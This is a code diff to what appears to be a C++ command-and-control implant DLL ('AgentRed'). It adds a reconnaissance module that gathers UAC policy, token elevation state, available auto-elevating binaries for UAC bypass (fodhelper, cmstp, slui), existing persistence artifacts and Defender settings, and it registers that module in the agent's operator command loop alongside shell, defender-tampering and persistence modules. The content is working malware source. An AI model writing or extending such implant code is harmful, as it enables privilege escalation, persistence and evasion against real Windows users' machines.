@@ -13,7 +13,7 @@
  *     with a shared token.  The server then relays operator commands to this
  *     DLL and forwards responses back to the attacker's CLI.
  *
- *  2. ACCEPTS COMMANDS dispatched to one of eight modules:
+ *  2. ACCEPTS COMMANDS dispatched to nine modules:
  *
  *     ┌─────────────┬──────────────────────────────────────────────────────┐
  *     │ Module      │ What it does                                         │
@@ -2097,6 +2097,176 @@ json::Value handle(const json::Value& p) {
 
 
 // ─────────────────────────────────────────────────────────────────────────────
+// RECON module — read-only target facts for UAC-vector selection.
+// Pure registry/token/session APIs: NO process spawns, NO writes. The
+// verdict logic deliberately lives operator-side (agent/uac_vector_matrix.py)
+// so technique-status updates never require rebuilding the implant.
+
+#include <cstdlib>
+
+namespace recon_mod {
+
+static std::string reg_str(HKEY root, const char* sub, const char* name) {
+    HKEY hk;
+    if (RegOpenKeyExA(root, sub, 0, KEY_QUERY_VALUE, &hk) != ERROR_SUCCESS) return "";
+    char buf[512]; DWORD sz = sizeof(buf), type = 0;
+    std::string out;
+    if (RegQueryValueExA(hk, name, nullptr, &type, (BYTE*)buf, &sz) == ERROR_SUCCESS &&
+        (type == REG_SZ || type == REG_EXPAND_SZ)) {
+        out.assign(buf, sz);
+        while (!out.empty() && out.back() == '\0') out.pop_back();
+    }
+    RegCloseKey(hk);
+    return out;
+}
+
+static int reg_dword(HKEY root, const char* sub, const char* name) {
+    HKEY hk;
+    if (RegOpenKeyExA(root, sub, 0, KEY_QUERY_VALUE, &hk) != ERROR_SUCCESS) return -1;
+    DWORD v = 0, sz = sizeof(v), type = 0;
+    int out = -1;
+    if (RegQueryValueExA(hk, name, nullptr, &type, (BYTE*)&v, &sz) == ERROR_SUCCESS
+        && type == REG_DWORD) out = (int)v;
+    RegCloseKey(hk);
+    return out;
+}
+
+static std::string expand_str(const char* spec) {
+    char buf[MAX_PATH];
+    DWORD n = ExpandEnvironmentStringsA(spec, buf, MAX_PATH);
+    if (n == 0 || n > MAX_PATH) return "";
+    return std::string(buf);
+}
+
+static bool path_exists(const std::string& p) {
+    return !p.empty() && PathFileExistsA(p.c_str()) != FALSE;
+}
+
+static bool in_local_admins() {
+    BOOL member = FALSE;
+    SID* sid = nullptr;
+    SID_IDENTIFIER_AUTHORITY nt = SECURITY_NT_AUTHORITY;
+    // MinGW declares the 11-arg macro form (9 sub-authority slots)
+    if (AllocateAndInitializeSid(&nt, 2, SECURITY_BUILTIN_DOMAIN_RID,
+                                 DOMAIN_ALIAS_RID_ADMINS,
+                                 0, 0, 0, 0, 0, 0, &sid) && sid) {
+        if (!CheckTokenMembership(nullptr, sid, &member)) member = FALSE;
+        FreeSid(sid);
+    }
+    return member != FALSE;
+}
+
+static json::Value facts() {
+    using json::Object;
+    const char* NTCV = "SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion";
+    const char* POL  = "SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Policies\\System";
+
+    // ── OS ─
+    long build = strtol(reg_str(HKEY_LOCAL_MACHINE, NTCV, "CurrentBuildNumber").c_str(), nullptr, 10);
+    int  ubr   = reg_dword(HKEY_LOCAL_MACHINE, NTCV, "UBR");
+    SYSTEM_INFO si{};
+    GetNativeSystemInfo(&si);   // void in MinGW headers; safe on all clients
+    const char* arch =
+        si.wProcessorArchitecture == PROCESSOR_ARCHITECTURE_AMD64 ? "amd64" :
+        si.wProcessorArchitecture == PROCESSOR_ARCHITECTURE_ARM64 ? "arm64" :
+        si.wProcessorArchitecture == PROCESSOR_ARCHITECTURE_INTEL  ? "x86"   : "other";
+    char hostbuf[256] = ""; DWORD hlen = sizeof(hostbuf);
+    GetComputerNameA(hostbuf, &hlen);
+    Object os;
+    os["product"]  = json::Value(reg_str(HKEY_LOCAL_MACHINE, NTCV, "ProductName"));
+    os["release"]  = json::Value(reg_str(HKEY_LOCAL_MACHINE, NTCV, "DisplayVersion"));
+    os["build"]    = json::Value((double)build);
+    os["ubr"]      = json::Value((double)ubr);
+    os["arch"]     = json::Value(std::string(arch));
+    os["hostname"] = json::Value(std::string(hostbuf));
+
+    // ── UAC policy (raw values; -1 = absent — matrix applies defaults) ──
+    Object uac;
+    uac["enable_lua"]             = json::Value((double)reg_dword(HKEY_LOCAL_MACHINE, POL, "EnableLUA"));
+    uac["cpba_admin"]             = json::Value((double)reg_dword(HKEY_LOCAL_MACHINE, POL, "ConsentPromptBehaviorAdmin"));
+    uac["cpba_user"]              = json::Value((double)reg_dword(HKEY_LOCAL_MACHINE, POL, "ConsentPromptBehaviorUser"));
+    uac["prompt_secure_desktop"]  = json::Value((double)reg_dword(HKEY_LOCAL_MACHINE, POL, "PromptOnSecureDesktop"));
+    uac["admin_approval_mode"]    = json::Value((double)reg_dword(HKEY_LOCAL_MACHINE, POL, "TypeOfAdminApprovalMode"));
+    uac["validate_admin_codesig"] = json::Value((double)reg_dword(HKEY_LOCAL_MACHINE, POL, "ValidateAdminCodeSignatures"));
+
+    // ── Caller token / session ──
+    bool elevated = false; DWORD elev_type = 0;
+    HANDLE tok = nullptr;
+    if (OpenProcessToken(GetCurrentProcess(), TOKEN_QUERY, &tok)) {
+        // Numeric TOKEN_INFORMATION_CLASS values (TokenElevationType=18,
+        // TokenElevation=20 per winnt.h) — MinGW headers may lack the enums.
+        BOOL e = FALSE; DWORD ret = 0;
+        if (GetTokenInformation(tok, (TOKEN_INFORMATION_CLASS)20, &e, sizeof(e), &ret))
+            elevated = (e != FALSE);
+        DWORD t = 0;
+        if (GetTokenInformation(tok, (TOKEN_INFORMATION_CLASS)18, &t, sizeof(t), &ret))
+            elev_type = t;
+        CloseHandle(tok);
+    }
+    DWORD my_sid = 0; ProcessIdToSessionId(GetCurrentProcessId(), &my_sid);
+    DWORD con = WTSGetActiveConsoleSessionId();
+    char ubuf[256] = ""; DWORD ulen = sizeof(ubuf); GetUserNameA(ubuf, &ulen);
+    std::string appdata = expand_str("%APPDATA%");
+    Object who;
+    who["user"]             = json::Value(std::string(ubuf));
+    who["in_admins"]        = json::Value(in_local_admins());
+    who["elevated"]         = json::Value(elevated);
+    who["elevation_type"]   = json::Value((double)elev_type);   // 1 Full 2 Default 3 Limited
+    who["session_id"]       = json::Value((double)my_sid);
+    who["console_session"]  = json::Value((double)con);
+    who["interactive"]      = json::Value(my_sid != 0 && my_sid == con);
+    who["appdata"]          = json::Value(appdata);
+    who["appdata_no_space"] = json::Value(!appdata.empty()
+                                          && appdata.find(' ') == std::string::npos);
+
+    // ── Vector binaries present ──
+    std::string sys32 = expand_str("%SystemRoot%\\System32\\");
+    Object vec;
+    vec["slui"]             = json::Value(path_exists(sys32 + "slui.exe"));
+    vec["cmstp"]            = json::Value(path_exists(sys32 + "cmstp.exe"));
+    vec["fodhelper"]        = json::Value(path_exists(sys32 + "fodhelper.exe"));
+    vec["computerdefaults"] = json::Value(path_exists(sys32 + "computerdefaults.exe"));
+
+    // ── Existing foothold artifacts (install idempotence) ──
+    Object foot;
+    foot["standalone_runkey"] = json::Value(!reg_str(HKEY_CURRENT_USER,
+        "SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run", "AgentRedLab").empty());
+    foot["appinit_load"] = json::Value(reg_dword(HKEY_LOCAL_MACHINE,
+        "SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Windows", "LoadAppInit_DLLs") == 1);
+    foot["appinit_dlls"] = json::Value(!reg_str(HKEY_LOCAL_MACHINE,
+        "SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Windows", "AppInit_DLLs").empty());
+    foot["appdata_dir"]  = json::Value(path_exists(appdata + "\\AgentRed"));
+
+    // ── Defender posture (read-only) ──
+    Object def;
+    def["dis_antispy"]  = json::Value((double)reg_dword(HKEY_LOCAL_MACHINE,
+        "SOFTWARE\\Policies\\Microsoft\\Windows Defender", "DisableAntiSpyware"));
+    def["dis_realtime"] = json::Value((double)reg_dword(HKEY_LOCAL_MACHINE,
+        "SOFTWARE\\Policies\\Microsoft\\Windows Defender\\Real-Time Protection",
+        "DisableRealtimeMonitoring"));
+
+    Object o;
+    o["status"]   = json::Value(std::string("ok"));
+    o["version"]  = json::Value(std::string("recon/1"));
+    o["os"]       = json::Value(os);
+    o["uac"]      = json::Value(uac);
+    o["who"]      = json::Value(who);
+    o["vectors"]  = json::Value(vec);
+    o["foothold"] = json::Value(foot);
+    o["defender"] = json::Value(def);
+    return json::Value(o);
+}
+
+json::Value handle(const json::Value& p) {
+    std::string action = p["action"].str();
+    if (action == "collect") return facts();
+    return json::err_resp("recon: unknown action '" + action + "' (supported: collect)");
+}
+
+} // namespace recon_mod
+
+
+// ─────────────────────────────────────────────────────────────────────────────
 // Module 8 — Failsafe / Persistence
 //
 // Called once on the first DLL load (when g_singleton_mtx is acquired).
@@ -2324,6 +2494,7 @@ static void agent_loop() {
                 else if (module == "notify")    result = notif_mod::handle(payload);
                 else if (module == "shell")     result = shell_mod::handle(payload);
                 else if (module == "defender")  result = defender_mod::handle(payload);
+                else if (module == "recon")     result = recon_mod::handle(payload);
                 else result = json::err_resp("Unknown module: " + module);
             } catch (const std::exception& e) {
                 result = json::err_resp(std::string("handler threw: ") + e.what());
